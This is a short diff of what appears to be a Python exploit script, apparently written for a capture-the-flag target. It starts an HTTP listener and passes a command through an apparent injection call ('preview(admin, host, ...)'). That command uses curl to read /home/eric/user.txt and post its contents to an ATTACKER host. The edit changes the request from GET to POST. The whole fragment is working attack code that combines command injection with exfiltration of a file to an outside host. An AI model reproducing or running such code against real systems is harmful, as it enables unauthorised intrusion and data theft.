@@ -220,7 +220,7 @@ def main():
     server = HTTPServer(("0.0.0.0", PORT), Handler)
     threading.Thread(target=server.serve_forever, daemon=True).start()
     preview(admin, host,
-        "curl -fsS --get --data-urlencode stage=user "
+        "curl -fsS -X POST --data-urlencode stage=user "
         "--data-urlencode value=\"$(cat /home/eric/user.txt)\" "
         "http://" + ATTACKER + ":" + str(PORT) + "/result")
     user_value = wait_result("user")
